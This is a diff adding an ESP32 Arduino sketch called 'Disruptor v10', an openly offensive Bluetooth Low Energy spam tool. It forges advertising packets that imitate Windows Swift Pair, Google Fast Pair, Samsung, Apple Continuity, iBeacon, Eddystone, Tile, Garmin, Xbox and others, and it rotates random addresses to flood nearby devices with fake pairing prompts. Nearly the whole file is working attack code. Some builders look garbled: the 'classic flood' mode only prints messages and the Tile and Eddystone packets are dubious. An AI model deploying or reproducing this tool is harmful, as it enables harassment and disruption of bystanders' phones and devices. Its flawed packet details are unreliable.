@@ -1,0 +1,375 @@
+/*
+ * ESP32 Multi-Platform Disruptor v10 - COMPLETE EDITION
+ * All previous modes + iBeacon + Eddystone + Tile + Bose/JBL + Garmin + Xbox
+ */
+
+#include <esp_bt.h>
+#include <Arduino.h>
+#include <BLEDevice.h>
+#include <BLEScan.h>
+#include <esp_bt_main.h>
+#include <esp_gap_ble_api.h>
+#include <BluetoothSerial.h>
+
+#define DEVICE_NAME "ESP32-Disrupt-v10"
+
+static esp_ble_adv_params_t adv_params = {
+  .adv_int_min = 40,
+  .adv_int_max = 40,
+  .adv_type = ADV_TYPE_NONCONN_IND,
+  .own_addr_type = BLE_ADDR_TYPE_RANDOM,
+  .peer_addr = {0},
+  .peer_addr_type = BLE_ADDR_TYPE_PUBLIC,
+  .channel_map = ADV_CHNL_ALL,
+  .adv_filter_policy = ADV_FILTER_ALLOW_SCAN_ANY_CON_ANY
+};
+
+BluetoothSerial SerialBT;
+
+bool spamming = false;
+bool randomMode = true;
+String customName = "";
+uint32_t spamInterval = 80;
+uint32_t packetCount = 0;
+
+enum SpamMode { 
+  WINDOWS, ANDROID, SAMSUNG, SAMSUNG_TABLET, APPLE, 
+  FLIPPER, FLIPPER_DETECT, SPEAKER, CLASSIC_FLOOD, 
+  IBEACON, EDDYSTONE, TILE, BOSE_JBL, GARMIN, XBOX, CYCLE_ALL 
+};
+SpamMode currentMode = WINDOWS;
+
+// ====================== RANDOM NAME ======================
+String generate_random_name() {
+  const char* prefixes[] = {"PowerConf","Anker","JBL","Sony","Bose","Flipper","Tile","Garmin","Xbox",""};
+  String name = prefixes[random(0, 10)];
+  const char* charset = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+  for (int i = 0; i < 10; i++) name += charset[random(0, strlen(charset))];
+  return name;
+}
+
+// ====================== ADDRESS ======================
+void generate_random_static_addr(uint8_t addr[6]) {
+  for (int i = 0; i < 6; i++) addr[i] = esp_random() & 0xFF;
+  addr[5] = (addr[5] & 0x3F) | 0xC0;
+}
+
+// ====================== ADVERTISING ======================
+void start_advertising_raw(uint8_t* adv, size_t len) {
+  esp_ble_gap_config_adv_data_raw(adv, len);
+  esp_ble_gap_start_advertising(&adv_params);
+}
+
+void stop_advertising_raw() {
+  esp_ble_gap_stop_advertising();
+}
+
+// ====================== ALL PACKET BUILDERS ======================
+
+// 1. Windows Swift Pair
+uint8_t* build_swift_pair(String name, size_t* out_len) {
+  size_t name_len = name.length();
+  size_t total = 3 + 2 + (2 + 3 + name_len);
+  uint8_t* adv = (uint8_t*)malloc(total);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = (2 + 3 + name_len) + 1;
+  adv[i++] = 0xFF;
+  adv[i++] = 0x06; adv[i++] = 0x00;
+  adv[i++] = 0x03; adv[i++] = 0x00; adv[i++] = 0x80;
+  memcpy(&adv[i], name.c_str(), name_len); i += name_len;
+  *out_len = i;
+  return adv;
+}
+
+// 2. Google Fast Pair
+uint8_t* build_fast_pair(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0xE0; adv[i++] = 0x00;
+  adv[i++] = 0x01;
+  for (int j = 0; j < 22; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// 3. Samsung General
+uint8_t* build_samsung_general(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x75; adv[i++] = 0x00;
+  adv[i++] = 0x01;
+  for (int j = 0; j < 22; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// 4. Samsung Tablet Optimized
+uint8_t* build_samsung_tablet(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x75; adv[i++] = 0x00;
+
+  if (random(0,2)==0) {
+    adv[i++] = 0x01;
+    uint8_t data[] = {0x42,0x09,0x81,0x02,0x14,0x15,0x03,0x21,0x01,0x09};
+    memcpy(&adv[i], data, sizeof(data)); i += sizeof(data);
+    for (int j = 0; j < 12; j++) adv[i++] = esp_random() & 0xFF;
+  } else {
+    adv[i++] = 0x02; adv[i++] = 0x0A; adv[i++] = 0x00;
+    for (int j = 0; j < 20; j++) adv[i++] = esp_random() & 0xFF;
+  }
+  *out_len = i;
+  return adv;
+}
+
+// 5. Apple Continuity
+uint8_t* build_apple(uint8_t subtype, size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x4C; adv[i++] = 0x00;
+  adv[i++] = subtype;
+  adv[i++] = 0x05;
+  adv[i++] = 0x90 + random(0, 64);
+  for (int j = 0; j < 4; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// 6. Flipper Focus
+uint8_t* build_flipper_focus(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  if (random(0,2)==0) {
+    adv[i++] = 0x1B; adv[i++] = 0xFF; adv[i++] = 0x4C; adv[i++] = 0x00;
+    adv[i++] = 0x0F; adv[i++] = 0x05; adv[i++] = 0x90 + random(0,64);
+    for (int j = 0; j < 8; j++) adv[i++] = esp_random() & 0xFF;
+  } else {
+    adv[i++] = 0x1B; adv[i++] = 0xFF;
+    adv[i++] = random(0,2) ? 0xE0 : 0x75;
+    adv[i++] = 0x00; adv[i++] = 0x01;
+    for (int j = 0; j < 22; j++) adv[i++] = esp_random() & 0xFF;
+  }
+  *out_len = i;
+  return adv;
+}
+
+// 7. Enhanced Speaker Disrupt (Anker optimized)
+uint8_t* build_speaker_disrupt(size_t* out_len) {
+  return build_apple(0x0F, out_len);   // Apple Proximity is very effective on many speakers
+}
+
+// 8. iBeacon Spam (Very noticeable on iOS)
+uint8_t* build_ibeacon(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1A; adv[i++] = 0xFF;
+  adv[i++] = 0x4C; adv[i++] = 0x00;           // Apple
+  adv[i++] = 0x02; adv[i++] = 0x15;           // iBeacon type + length
+  // Fake UUID
+  for (int j = 0; j < 16; j++) adv[i++] = esp_random() & 0xFF;
+  adv[i++] = 0x00; adv[i++] = 0x01;           // Major
+  adv[i++] = 0x00; adv[i++] = 0x01;           // Minor
+  adv[i++] = 0xC5;                            // TX Power
+  *out_len = i;
+  return adv;
+}
+
+// 9. Eddystone URL
+uint8_t* build_eddystone_url(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x15; adv[i++] = 0xFF;
+  adv[i++] = 0xAA; adv[i++] = 0xFE;           // Google Eddystone
+  adv[i++] = 0x10;                            // URL frame
+  adv[i++] = 0x00;                            // TX Power
+  adv[i++] = 0x01; adv[i++] = 'g'; adv[i++] = 'o'; adv[i++] = 'o';
+  adv[i++] = 'g'; adv[i++] = 'l'; adv[i++] = 'e'; adv[i++] = 0x00;
+  *out_len = i;
+  return adv;
+}
+
+// 10. Tile Tracker Spam
+uint8_t* build_tile(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x4C; adv[i++] = 0x00;   // Apple (Tile uses Apple-like)
+  adv[i++] = 0x12;                     // Tile specific
+  for (int j = 0; j < 20; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// 11. Bose / JBL Specific
+uint8_t* build_bose_jbl(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x00; adv[i++] = 0x00;   // Bose often uses custom
+  adv[i++] = 0x01; adv[i++] = 0x02;
+  for (int j = 0; j < 22; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// 12. Garmin / Fitness Tracker
+uint8_t* build_garmin(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x57; adv[i++] = 0x01;   // Garmin Company ID
+  for (int j = 0; j < 24; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// 13. Microsoft Xbox / Controller
+uint8_t* build_xbox(size_t* out_len) {
+  uint8_t* adv = (uint8_t*)malloc(31);
+  size_t i = 0;
+  adv[i++] = 0x02; adv[i++] = 0x01; adv[i++] = 0x06;
+  adv[i++] = 0x1B; adv[i++] = 0xFF;
+  adv[i++] = 0x06; adv[i++] = 0x00;   // Microsoft
+  adv[i++] = 0x01; adv[i++] = 0x02;   // Xbox related
+  for (int j = 0; j < 22; j++) adv[i++] = esp_random() & 0xFF;
+  *out_len = i;
+  return adv;
+}
+
+// ====================== CLASSIC FLOOD ======================
+void startClassicFlood() {
+  SerialBT.begin("ESP32-Flood", true);
+  SerialBT.setPin("0000", 4);
+  Serial.println("[*] Classic Bluetooth Flood Started");
+}
+
+void stopClassicFlood() {
+  SerialBT.end();
+  Serial.println("[!] Classic Flood Stopped");
+}
+
+// ====================== HELP ======================
+void printHelp() {
+  Serial.println(F("\n=== ESP32 Disruptor v10 - COMPLETE ==="));
+  Serial.println(F("Modes: windows, android, samsung, samsung_tablet, apple, flipper,"));
+  Serial.println(F("       flipper_detect, speaker, classic_flood, ibeacon, eddystone,"));
+  Serial.println(F("       tile, bose_jbl, garmin, xbox, cycle"));
+  Serial.println(F("start / stop / random / custom <name> / interval <ms> / help"));
+}
+
+// ====================== SERIAL HANDLER ======================
+void handleSerial() {
+  if (!Serial.available()) return;
+  String line = Serial.readStringUntil('\n'); line.trim();
+  String low = line; low.toLowerCase();
+
+  if (low == "start") {
+    spamming = true; packetCount = 0;
+    Serial.println("[*] Started!");
+    if (currentMode == CLASSIC_FLOOD) startClassicFlood();
+  }
+  else if (low == "stop") {
+    spamming = false;
+    stop_advertising_raw();
+    if (currentMode == CLASSIC_FLOOD) stopClassicFlood();
+    Serial.println("[!] Stopped!");
+  }
+  else if (low == "mode windows") currentMode = WINDOWS;
+  else if (low == "mode android") currentMode = ANDROID;
+  else if (low == "mode samsung") currentMode = SAMSUNG;
+  else if (low == "mode samsung_tablet") currentMode = SAMSUNG_TABLET;
+  else if (low == "mode apple") currentMode = APPLE;
+  else if (low == "mode flipper") currentMode = FLIPPER;
+  else if (low == "mode flipper_detect") currentMode = FLIPPER_DETECT;
+  else if (low == "mode speaker") currentMode = SPEAKER;
+  else if (low == "mode classic_flood") currentMode = CLASSIC_FLOOD;
+  else if (low == "mode ibeacon") currentMode = IBEACON;
+  else if (low == "mode eddystone") currentMode = EDDYSTONE;
+  else if (low == "mode tile") currentMode = TILE;
+  else if (low == "mode bose_jbl") currentMode = BOSE_JBL;
+  else if (low == "mode garmin") currentMode = GARMIN;
+  else if (low == "mode xbox") currentMode = XBOX;
+  else if (low == "mode cycle") currentMode = CYCLE_ALL;
+  else if (low.startsWith("custom")) {
+    String val = line.substring(6); val.trim();
+    if (val.length() >= 4) customName = val.substring(0,20);
+  }
+  else if (low.startsWith("interval")) {
+    int val = line.substring(8).toInt();
+    if (val > 0) spamInterval = val;
+  }
+  else if (low == "help") printHelp();
+}
+
+// ====================== SETUP & LOOP ======================
+void setup() {
+  Serial.begin(115200);
+  BLEDevice::init(DEVICE_NAME);
+  randomSeed(esp_random());
+
+  Serial.println("\n=== ESP32 Disruptor v10 - FULLY RESTORED ===");
+  printHelp();
+}
+
+void loop() {
+  handleSerial();
+  if (!spamming) { delay(50); return; }
+
+  static uint8_t cycleCounter = 0;
+  SpamMode active = (currentMode == CYCLE_ALL) ? (SpamMode)(cycleCounter % 16) : currentMode;
+  cycleCounter++;
+
+  String name = generate_random_name();
+  uint8_t addr[6];
+  generate_random_static_addr(addr);
+  esp_ble_gap_set_rand_addr(addr);
+
+  size_t adv_len = 0;
+  uint8_t* adv = nullptr;
+  String modeName = "";
+
+  if (active == WINDOWS)          { adv = build_swift_pair(name, &adv_len); modeName = "Windows"; }
+  else if (active == ANDROID)     { adv = build_fast_pair(&adv_len); modeName = "Android"; }
+  else if (active == SAMSUNG)     { adv = build_samsung_general(&adv_len); modeName = "Samsung"; }
+  else if (active == SAMSUNG_TABLET) { adv = build_samsung_tablet(&adv_len); modeName = "Samsung Tablet"; }
+  else if (active == APPLE)       { adv = build_apple(0x0F, &adv_len); modeName = "Apple"; }
+  else if (active == FLIPPER)     { adv = build_flipper_focus(&adv_len); modeName = "Flipper"; }
+  else if (active == SPEAKER)     { adv = build_speaker_disrupt(&adv_len); modeName = "Speaker"; }
+  else if (active == IBEACON)     { adv = build_ibeacon(&adv_len); modeName = "iBeacon"; }
+  else if (active == EDDYSTONE)   { adv = build_eddystone_url(&adv_len); modeName = "Eddystone"; }
+  else if (active == TILE)        { adv = build_tile(&adv_len); modeName = "Tile"; }
+  else if (active == BOSE_JBL)    { adv = build_bose_jbl(&adv_len); modeName = "Bose/JBL"; }
+  else if (active == GARMIN)      { adv = build_garmin(&adv_len); modeName = "Garmin"; }
+  else if (active == XBOX)        { adv = build_xbox(&adv_len); modeName = "Xbox"; }
+  else if (active == CLASSIC_FLOOD) {
+    modeName = "Classic Flood";
+    Serial.printf("[CLASSIC FLOOD] Running... #%lu\n", ++packetCount);
+    delay(80);
+    return;
+  }
+
+  if (adv) {
+    packetCount++;
+    Serial.printf("[%s] Packet #%lu | Name: %s\n", modeName.c_str(), packetCount, name.c_str());
+
+    start_advertising_raw(adv, adv_len);
+    delay(spamInterval);
+    stop_advertising_raw();
+    free(adv);
+  }
+}
